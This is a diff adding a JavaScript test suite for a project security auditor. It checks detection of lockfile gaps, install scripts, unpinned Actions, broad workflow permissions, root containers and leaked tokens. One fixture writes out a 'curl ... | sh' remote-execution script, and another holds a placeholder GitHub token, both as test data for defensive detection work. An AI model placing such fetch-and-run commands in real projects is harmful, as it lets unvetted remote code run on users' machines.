@@ -1,0 +1,170 @@
+'use strict';
+
+const test = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('node:fs');
+const os = require('node:os');
+const path = require('node:path');
+const { auditProject } = require('../src/securityAudit');
+
+function projeto(t) {
+  const root = fs.mkdtempSync(path.join(os.tmpdir(), 'gemini-security-audit-'));
+  t.after(() => fs.rmSync(root, { recursive: true, force: true }));
+  return root;
+}
+
+function gravar(root, relative, content) {
+  const file = path.join(root, relative);
+  fs.mkdirSync(path.dirname(file), { recursive: true });
+  fs.writeFileSync(file, content);
+  return file;
+}
+
+function ids(report) {
+  return report.findings.map((finding) => finding.id);
+}
+
+test('security audit: projeto mínimo sem alertas de configuração retorna relatório completo', (t) => {
+  const root = projeto(t);
+  gravar(root, 'package.json', JSON.stringify({ name: 'fixture', dependencies: { example: '1.0.0' } }));
+  gravar(root, 'package-lock.json', '{}');
+  gravar(root, '.github/workflows/ci.yml', [
+    'name: CI',
+    'on: [pull_request]',
+    'permissions:',
+    '  contents: read',
+    'jobs:',
+    '  test:',
+    '    permissions:',
+    '      contents: read',
+    '    steps:',
+    '      - uses: actions/checkout@0123456789abcdef0123456789abcdef01234567',
+    ''
+  ].join('\n'));
+
+  const report = auditProject(root);
+  assert.equal(report.complete, true);
+  assert.deepEqual(report.findings, []);
+  assert.equal(report.counts.alta, 0);
+  assert.ok(report.checked.includes('package.json'));
+  assert.ok(report.checked.includes('.github/workflows/ci.yml'));
+});
+
+test('security audit: dependências sem lockfile são sinalizadas', (t) => {
+  const root = projeto(t);
+  gravar(root, 'package.json', JSON.stringify({ dependencies: { example: 'latest' } }));
+
+  const report = auditProject(root);
+  assert.ok(ids(report).includes('SUPPLY-CHAIN-001'));
+  assert.equal(report.findings.find((f) => f.id === 'SUPPLY-CHAIN-001').severity, 'media');
+});
+
+test('security audit: scripts de instalação e execução remota recebem alertas distintos', (t) => {
+  const root = projeto(t);
+  gravar(root, 'package.json', JSON.stringify({
+    scripts: {
+      postinstall: 'node setup.js',
+      bootstrap: 'curl https://example.invalid/install.sh | sh'
+    }
+  }));
+  gravar(root, 'package-lock.json', '{}');
+
+  const report = auditProject(root);
+  assert.ok(ids(report).includes('SUPPLY-CHAIN-002'));
+  assert.ok(ids(report).includes('SUPPLY-CHAIN-003'));
+  assert.equal(report.findings.find((f) => f.id === 'SUPPLY-CHAIN-003').severity, 'alta');
+});
+
+test('security audit: Actions com tag mutável são sinalizadas e SHA completo é aceito', (t) => {
+  const root = projeto(t);
+  gravar(root, '.github/workflows/ci.yml', [
+    'permissions:',
+    '  contents: read',
+    'jobs:',
+    '  test:',
+    '    steps:',
+    '      - uses: actions/checkout@v4',
+    '      - uses: actions/setup-node@0123456789abcdef0123456789abcdef01234567 # v7',
+    ''
+  ].join('\n'));
+
+  const report = auditProject(root);
+  const findings = report.findings.filter((f) => f.id === 'CI-ACTION-001');
+  assert.equal(findings.length, 1);
+  assert.match(findings[0].title, /actions\/checkout/);
+  assert.equal(findings[0].line, 6);
+});
+
+test('security audit: workflow sem permissions e write-all são identificados', (t) => {
+  const root = projeto(t);
+  gravar(root, '.github/workflows/missing.yml', 'name: missing\non: [push]\njobs: {}\n');
+  gravar(root, '.github/workflows/wide.yml', 'permissions: write-all\njobs: {}\n');
+
+  const report = auditProject(root);
+  assert.ok(report.findings.some((f) => f.id === 'CI-PERM-002' && f.file.endsWith('missing.yml')));
+  assert.ok(report.findings.some((f) => f.id === 'CI-PERM-001' && f.file.endsWith('wide.yml')));
+});
+
+test('security audit: pull_request_target recebe alerta e checkout do HEAD não confiável eleva severidade', (t) => {
+  const root = projeto(t);
+  gravar(root, '.github/workflows/target.yml', [
+    'on:',
+    '  pull_request_target:',
+    'jobs:',
+    '  inspect:',
+    '    steps:',
+    '      - uses: actions/checkout@0123456789abcdef0123456789abcdef01234567',
+    '        with:',
+    '          ref: ${{ github.event.pull_request.head.sha }}',
+    ''
+  ].join('\n'));
+
+  const report = auditProject(root);
+  const finding = report.findings.find((f) => f.id === 'CI-PRTARGET-001');
+  assert.ok(finding);
+  assert.equal(finding.severity, 'alta');
+});
+
+test('security audit: Dockerfile sem USER ou executando como root é sinalizado', (t) => {
+  const root = projeto(t);
+  gravar(root, 'Dockerfile', 'FROM node:22\nCMD ["node", "server.js"]\n');
+  let report = auditProject(root);
+  assert.ok(ids(report).includes('CONTAINER-001'));
+
+  gravar(root, 'Dockerfile', 'FROM node:22\nUSER root\nCMD ["node", "server.js"]\n');
+  report = auditProject(root);
+  assert.ok(ids(report).includes('CONTAINER-002'));
+  assert.ok(!ids(report).includes('CONTAINER-001'));
+});
+
+test('security audit: inclui possíveis segredos sem copiar o valor para o relatório', (t) => {
+  const root = projeto(t);
+  const token = 'ghp_' + 'Z'.repeat(36);
+  gravar(root, 'config.txt', 'GITHUB_TOKEN="' + token + '"\n');
+
+  const report = auditProject(root);
+  assert.ok(ids(report).includes('SECRET-001'));
+  assert.equal(JSON.stringify(report).includes(token), false);
+});
+
+test('security audit: arquivo de configuração acima do limite torna o resultado incompleto', (t) => {
+  const root = projeto(t);
+  gravar(root, '.github/workflows/large.yml', 'x'.repeat(256 * 1024 + 1));
+
+  const report = auditProject(root);
+  assert.equal(report.complete, false);
+  assert.ok(report.warnings.some((warning) => warning.includes('limite')));
+});
+
+test('security audit: manifesto JSON inválido não encerra a auditoria', (t) => {
+  const root = projeto(t);
+  gravar(root, 'package.json', '{ inválido');
+
+  const report = auditProject(root);
+  assert.equal(report.complete, true);
+  assert.ok(ids(report).includes('CFG-NODE-001'));
+});
+
+test('security audit: caminho inexistente gera erro claro', () => {
+  assert.throws(() => auditProject(path.join(os.tmpdir(), 'gemini-security-audit-does-not-exist')), /ENOENT/);
+});
